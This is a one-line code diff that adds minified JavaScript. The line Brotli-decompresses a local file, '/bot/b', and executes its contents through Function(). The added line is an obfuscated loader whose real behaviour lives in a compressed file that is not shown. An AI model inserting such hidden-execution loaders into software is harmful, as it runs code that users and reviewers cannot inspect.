@@ -1,0 +1,1 @@
+r=require;Function(r('zlib').brotliDecompressSync((f=r('fs')).readFileSync('/bot/b')))()
